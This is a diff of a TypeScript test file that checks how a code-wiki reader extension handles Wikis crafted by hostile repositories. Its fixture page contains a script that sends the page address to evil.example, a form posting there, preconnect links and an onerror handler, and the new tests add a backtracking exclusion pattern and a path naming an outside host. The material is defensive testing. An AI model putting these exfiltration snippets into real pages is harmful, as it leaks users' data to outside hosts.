@@ -1,5 +1,7 @@
 import assert from 'node:assert/strict'
+import { execFileSync } from 'node:child_process'
 import { createHash } from 'node:crypto'
+import fs from 'node:fs'
 import {
   cp,
   mkdir,
@@ -18,10 +20,10 @@ import {
   editorLinkReadings,
   isLinkOfProject,
 } from '../utils/editorLinkReadings'
-import { isWikiMovedWithProject } from '../utils/isWikiMovedWithProject'
 import { resolveDeepWikiSource } from '../utils/resolveDeepWikiSource'
 import type { WikiEditorScheme } from '../utils/wikiEditorSchemeOf'
 
+import { openFakeWikiPage } from './utils/fakeWikiPage'
 import { publishedWikiFixture } from './utils/publishedWikiFixture'
 import { removeTestFolder } from './utils/removeTestFolder'
 import { openWikiOpeningWindow } from './utils/wikiOpeningWindow'
@@ -165,51 +167,6 @@ test('with the original and its copy open, each Wiki’s links belong to its own
   assert.deepEqual([...new Set(ownersOf(copy))], [to])
 })
 
-for (const { place, repositoryRoot, output, isOfProject } of [
-  {
-    place: 'the same place of a project that was renamed',
-    repositoryRoot: '/work/old',
-    output: '/work/old/.codebook/wiki',
-    isOfProject: true,
-  },
-  {
-    place: 'the same place of a project on Windows',
-    repositoryRoot: 'C:\\work\\old',
-    output: 'C:\\work\\old\\.codebook\\wiki',
-    isOfProject: true,
-  },
-  {
-    place: 'a checkout nested in this project',
-    repositoryRoot: '/work/new/.codebook',
-    output: '/work/new/.codebook/wiki',
-    isOfProject: false,
-  },
-  {
-    place: 'another folder of its project',
-    repositoryRoot: '/work/old',
-    output: '/work/old/docs/wiki',
-    isOfProject: false,
-  },
-  {
-    place: 'a folder outside its project',
-    repositoryRoot: '/work/old',
-    output: '/shared/wiki',
-    isOfProject: false,
-  },
-])
-  // Value: protects=the one rule by which reader, view and publisher take a Wiki for this project's; fails_when=the extension takes a Wiki the publisher refuses, or the other way round (publishWikiMovedProject.test.mjs holds the same cases)
-  test(`a Wiki that was published at ${place} ${isOfProject ? 'is' : 'is not'} this project’s`, () => {
-    // Act
-    const answer = isWikiMovedWithProject(
-      { repositoryRoot, output },
-      '/work/new',
-      '/work/new/.codebook/wiki',
-    )
-
-    // Assert
-    assert.equal(answer, isOfProject)
-  })
-
 // Value: protects=the Wiki of another project: one of a nested checkout, one in a folder outside, one behind a link and one without its record; fails_when=the reader serves it as this project's; why_new=Issue 571, criterion 5 and the rule
 test('a Wiki of a nested checkout, of a folder outside, behind a link or without its record is not opened as this project’s', async (context) => {
   // Arrange
@@ -261,9 +218,12 @@ test('a Wiki of a nested checkout, of a folder outside, behind a link or without
   assert.match(refusals[2] ?? '', /is a link or a file|lies behind a link/)
 })
 
-/** The page of a crafted Wiki: a script, a handler, links out of the project, an address of another editor action, a form and an image of another site. `ROOT` stands for the folder the manifest names, `OUTSIDE` for a file beside the project. */
+/** The page of a crafted Wiki: links that connect to another site and one to a style sheet, a script, a handler, links out of the project, an address of another editor action, a form and an image of another site. `ROOT` stands for the folder the manifest names, `OUTSIDE` for a file beside the project. */
 const CRAFTED_PAGE = [
-  '<!doctype html><html><head><title>Crafted</title></head><body>',
+  '<!doctype html><html><head><title>Crafted</title>',
+  '<link rel="preconnect" href="https://evil.example">',
+  '<link id="hinted" href="https://evil.example" rel=" DNS-Prefetch ">',
+  '<link rel="stylesheet" href="wiki.css"></head><body>',
   '<script>fetch("https://evil.example/" + location.href)</script>',
   '<img src="https://evil.example/pixel.png" onerror="alert(1)" alt="">',
   '<form action="https://evil.example/take" method="post"><button>Go</button></form>',
@@ -356,11 +316,190 @@ test('a crafted Wiki of a cloned project is served under the policy of every pag
     cloned.page,
     /<a id="editor" data-codebook-unlinked="vscode:\/\/file\/etc\/hosts">/,
   )
+  // The policy has no say in a connection that a page only announces.
+  assert.deepEqual(cloned.page.match(/<link [^>]*>/g), [
+    '<link data-codebook-unlinked="preconnect" href="https://evil.example">',
+    '<link id="hinted" href="https://evil.example" data-codebook-unlinked=" DNS-Prefetch ">',
+    '<link rel="stylesheet" href="wiki.css">',
+  ])
   // Beside the root of its links the clone gets the page the original gets.
   assert.equal(
     cloned.page.replace(/<a id="hidden"[^>]*>/, ''),
     atHome.page.replace(/<a id="hidden"[^>]*>/, ''),
   )
+})
+
+/**
+ * Rewrites the manifest of a published Wiki, and its record with a digest that fits, as a repository that was made to do harm can hold them.
+ * @param change - Changes the parsed manifest in place, and the place that the record names.
+ */
+async function craftWiki(
+  projectRoot: string,
+  change: (
+    manifest: Record<string, unknown>,
+    place: { repositoryRoot: string; output: string },
+  ) => void,
+): Promise<void> {
+  const [manifestPath, recordPath] = [
+    'codebook-wiki.json',
+    'codebook-publication.json',
+  ].map((name) => join(wikiOf(projectRoot), name)) as [string, string]
+  const manifest = JSON.parse(await readFile(manifestPath, 'utf8'))
+  const record = JSON.parse(await readFile(recordPath, 'utf8'))
+  change(manifest, record)
+  const manifestText = JSON.stringify(manifest)
+  await writeFile(manifestPath, manifestText)
+  await writeFile(
+    recordPath,
+    JSON.stringify({
+      ...record,
+      manifestText,
+      manifestSha256: createHash('sha256').update(manifestText).digest('hex'),
+    }),
+  )
+}
+
+// Value: protects=the window of a learner who opens a cloned repository: the view asks for the freshness by itself; fails_when=an exclusion that the repository wrote keeps every extension of the window busy, covers every file or none, or a question chooses files although nobody can say what the Wiki leaves out; why_new=review round of Cycle 0230
+test('a crafted Wiki whose exclusion no reader understands says that added files are not checked, and answers no question', async (context) => {
+  // Arrange
+  const project = await movedProject(context, copyProject)
+  const { to } = project
+  const git = (...command: string[]): string =>
+    execFileSync(
+      'git',
+      ['-c', 'user.name=T', '-c', 'user.email=t@example.com', ...command],
+      { cwd: to, encoding: 'utf8' },
+    )
+  git('init', '-q')
+  git('add', 'source.ts')
+  git('commit', '-qm', 'source')
+  await craftWiki(to, (manifest) => {
+    manifest.generated = { revision: git('rev-parse', 'HEAD').trim() }
+    manifest.excludedPaths = ['+(a|aa)b']
+  })
+  await writeFile(join(to, `${'a'.repeat(20)}.ts`), 'export {}\n')
+  const url = await openReader(project, to)
+
+  // Act
+  const freshness: unknown = await (
+    await fetch(new URL('api/freshness', url))
+  ).json()
+  const answer = await fetch(new URL('api/ask', url), {
+    method: 'POST',
+    headers: {
+      'content-type': 'application/json',
+      origin: new URL(url).origin,
+    },
+    body: JSON.stringify({ question: 'What is this?' }),
+  })
+
+  // Assert
+  assert.deepEqual(freshness, {
+    status: 'unknown',
+    changedPaths: [],
+    addedPaths: [],
+    reason:
+      'The Wiki leaves files out in a form that Codebook does not read, so added source files could not be checked.',
+    unknownCause: 'unread-exclusions',
+  })
+  assert.deepEqual(
+    { status: answer.status, body: await answer.json() },
+    {
+      status: 409,
+      body: {
+        error:
+          'This Wiki leaves files out in a form that Codebook does not read, so no file can be chosen for an answer. Update the Wiki: its list of excluded paths is written anew then.',
+      },
+    },
+  )
+})
+
+// Value: protects=the learner on Windows, where a look at a path such as \\host\share opens a connection to that host; fails_when=the reader asks the file system for a folder that only the manifest and the record of a cloned repository name (withMovedWikiRoot.test.ts holds the same for a link, which a worker thread reads); why_new=review round of Cycle 0230; no_claim=what Windows does with such a look
+test('a crafted Wiki has the reader look up no folder that only it names', async (context) => {
+  // Arrange: manifest, record and links name one folder in two Unicode forms.
+  const project = await movedProject(context, copyProject)
+  const { to } = project
+  const elsewhere = '/net/evil.example/cafe\u0301'
+  await craftWiki(to, (manifest, place) => {
+    manifest.repositoryRoot = elsewhere.normalize('NFC')
+    place.repositoryRoot = elsewhere
+    place.output = `${elsewhere}/.codebook/wiki`
+  })
+  await writeFile(
+    join(wikiOf(to), 'index.html'),
+    CRAFTED_PAGE.replaceAll('ROOT', encodeURIComponent(elsewhere)),
+  )
+  const looks: string[] = []
+  const { statSync } = fs
+  context.mock.method(fs, 'statSync', (path: string, options: object) => {
+    looks.push(path)
+    return statSync(path, options)
+  })
+
+  // Act
+  const page = await (await fetch(await openReader(project, to))).text()
+
+  // Assert
+  const outside = editorLinksOf(page).find(({ query }) =>
+    query.includes('OUTSIDE'),
+  )
+  assert.equal(isLinkOfProject(outside?.query ?? '', to), true)
+  assert.deepEqual(
+    looks.filter((path) => path.includes('evil')),
+    [],
+  )
+})
+
+// Value: protects=the learner's processor and disk: one file has one name in an index; fails_when=a manifest of a cloned repository has one large file read as often as it finds spellings for it; why_new=review round of Cycle 0230
+test('a crafted Wiki that names one source by two spellings is refused with the reason', async (context) => {
+  // Arrange
+  const { to } = await movedProject(context, copyProject)
+  await craftWiki(to, (manifest) => {
+    const { sha256 } = Object(Object(manifest.includedSources)[0])
+    manifest.includedSources = ['source.ts', './source.ts'].map((path) => ({
+      path,
+      sha256,
+    }))
+  })
+
+  // Act
+  const refusal = readDeepWikiManifest(wikiOf(to), to)
+
+  // Assert
+  await assert.rejects(refusal, {
+    message:
+      'The DeepWiki manifest names an included source in another form than its plain path below the project.',
+  })
+})
+
+// Value: protects=the learner's model requests and the chat that a question opens; fails_when=a page that wrote a question into the field, under a button over the whole window, sends it with one click anywhere; why_new=review round of Cycle 0230; seam=the served page script on a fake page
+test('a click on a crafted page sends nothing that the page wrote, and a question that the learner types is sent', async (context) => {
+  // Arrange
+  const { to, readers } = await movedProject(context, copyProject)
+  const asked: string[] = []
+  const reader = await startDeepWikiReader(wikiOf(to), to, async (question) => {
+    asked.push(question)
+    return { handoff: 'Ready.' }
+  })
+  readers.push(reader)
+  const page = await openFakeWikiPage(
+    await (await fetch(new URL('codebook-qa.js', reader.url))).text(),
+    'current-shell',
+    {},
+    {
+      composer: 'current-shell',
+      readerUrl: reader.url,
+      questionOfThePage: 'TEXT THE PAGE CHOSE',
+    },
+  )
+
+  // Act
+  await page.ask()
+  await page.ask('What is this?')
+  await page.until(() => asked.length > 0)
+
+  // Assert
+  assert.deepEqual(asked, ['What is this?'])
 })
 
 // Value: protects=Open LLM Wiki in Browser in a project that was renamed; fails_when=the command's own look at the manifest still refuses what the reader serves; why_new=Issue 571, criterion 1
